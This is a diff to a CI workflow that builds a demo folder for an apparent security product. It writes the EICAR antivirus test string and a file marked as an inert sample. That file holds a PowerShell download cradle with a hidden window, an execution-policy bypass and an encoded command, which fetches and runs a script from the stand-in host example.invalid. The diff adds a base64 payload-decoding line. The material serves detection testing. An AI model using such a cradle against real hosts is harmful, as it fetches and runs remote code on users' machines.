@@ -73,7 +73,7 @@ jobs:
           New-Item -ItemType Directory -Force $demo | Out-Null
           $eicar = 'X5O!P%@AP[4\PZX54(P^)7CC)7}$' + 'EICAR-STANDARD-' + 'ANTIVIRUS-TEST-FILE!$H+H*'
           [IO.File]::WriteAllText((Join-Path $demo 'eicar-test.com'), $eicar, [Text.Encoding]::ASCII)
-          $cradle = "# Echantillon de test UPLINE (inerte)`npowershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand VABlAHMAdAAgAFUAUABMAEkATgBFACAAaQBuAGUAcgB0AGUAIAB1AG4AaQBxAHUAZQBtAGUAbgB0ACAAcABvAHUAcgAgAGwAZQBzACAAdABlAHMAdABzAA==`nIEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1')`n"
+          $cradle = "# Echantillon de test UPLINE (inerte)`npowershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand VABlAHMAdAAgAFUAUABMAEkATgBFACAAaQBuAGUAcgB0AGUAIAB1AG4AaQBxAHUAZQBtAGUAbgB0ACAAcABvAHUAcgAgAGwAZQBzACAAdABlAHMAdABzAA==`n`$p = [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String(`$payload))`nIEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1')`n"
           [IO.File]::WriteAllText((Join-Path $demo 'chargeur.ps1'), $cradle)
           'UPLINE SECURITY - fichier sain.' | Set-Content (Join-Path $demo 'lisez-moi.txt')
           Get-ChildItem $demo | Format-Table Name, Length
